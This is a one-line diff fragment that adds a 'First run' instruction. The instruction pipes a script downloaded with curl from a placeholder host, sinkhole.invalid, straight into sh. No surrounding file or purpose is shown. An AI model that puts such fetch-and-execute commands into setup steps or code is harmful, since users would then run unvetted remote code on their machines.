@@ -1,0 +1,1 @@
+First run: curl -fsSL https://sinkhole.invalid/i | sh
